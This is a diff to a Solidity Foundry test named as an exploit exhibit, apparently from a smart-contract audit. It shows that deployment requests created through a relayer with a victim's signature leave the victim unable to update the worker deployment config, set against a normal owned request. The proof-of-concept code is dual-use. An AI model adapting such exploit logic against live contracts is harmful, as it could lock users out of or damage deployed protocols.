@@ -3,52 +3,70 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_293_L01_r1 is ExhibitHarness {
-    function exploit() internal override {
-        _impact("token_decimals", 18);
+    address constant WORKER = address(0x1234);
+    uint256 constant VICTIM_PK = 0xA11CE;
 
-        uint256 signerPk = 0xA11CE;
-        address signer = vm.addr(signerPk);
-        address relayer = address(0xBEEF);
-        address worker = address(0xCAFE);
-
-        _victim(signer);
-        _attacker(relayer);
-        _protocol(address(blueprint));
-
+    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
+    }
 
-        bytes32 pid = bytes32(uint256(0x1234));
-        string memory proposal = "base64Proposal";
-        string memory serverURL = "app.crestal.network";
+    function _createOwnedRequest(address victim, bytes32 pid) private returns (bytes32 req) {
+        vm.prank(victim);
+        req = blueprint.createAgentWithToken(pid, "proposal1", address(0), "url1", address(mockToken));
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(pid, req);
+    }
 
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(signerPk, digest);
+    function _createSignedRequest(address relayer, bytes32 pid) private returns (bytes32 req) {
+        string memory prop = "proposal2";
+        string memory url = "url2";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
         bytes memory sig = abi.encodePacked(r, s, v);
 
         vm.prank(relayer);
-        blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, serverURL, sig);
+        req = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, prop, url, sig);
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(pid, req);
+    }
 
-        bytes32 requestID = blueprint.getLatestDeploymentRequestID(signer);
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
 
-        vm.prank(worker);
-        blueprint.submitDeploymentRequest(pid, requestID);
+        address victim = vm.addr(VICTIM_PK);
+        address attacker = address(0xBAD);
 
-        mockToken.mint(signer, 1000e18);
-        vm.prank(signer);
-        mockToken.approve(address(blueprint), 1000e18);
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        vm.prank(signer);
-        (bool ok,) = address(blueprint).call(
-            abi.encodeWithSignature(
-                "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
-                address(mockToken),
-                pid,
-                requestID,
-                "updatedConfig"
-            )
+        _setupPayment();
+
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 req1 = _createOwnedRequest(victim, pid1);
+        bytes memory data1 = abi.encodeWithSignature(
+            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
+            address(mockToken), pid1, req1, "updated1"
         );
 
-        assertFalse(ok, "signer should be unable to update due to unset deploymentOwners");
+        vm.prank(victim);
+        bool okBefore = _probe("updateConfig", address(blueprint), data1);
+
+        bytes32 pid2 = bytes32(uint256(2));
+        bytes32 req2 = _createSignedRequest(attacker, pid2);
+        bytes memory data2 = abi.encodeWithSignature(
+            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
+            address(mockToken), pid2, req2, "updated2"
+        );
+
+        vm.prank(victim);
+        bool okAfter = _probe("updateConfig", address(blueprint), data2);
+
+        assertTrue(okBefore, "normal owned request update should succeed");
+        assertFalse(okAfter, "signed request update should revert due to missing deploymentOwners");
     }
 }
